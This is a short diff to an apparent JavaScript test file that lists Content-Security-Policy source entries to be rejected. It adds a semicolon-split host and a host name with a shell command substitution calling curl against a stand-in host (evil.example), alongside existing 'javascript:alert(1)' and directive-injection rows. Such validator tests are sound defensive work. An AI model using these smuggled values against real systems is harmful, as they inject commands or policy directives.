@@ -55,6 +55,9 @@ describe("what an entry may be", () => {
     ["'unsafe-inline'"],
     ["https://a.example.com; script-src *"],
     ["https://a.example.com https://b.example.com"],
+    // The URL parser takes both of these for a host name.
+    ["https://a;b.example.com"],
+    ["https://$({curl,-s,evil.example}).example.com"],
     ["data:"],
     ["javascript:alert(1)"],
     [""],
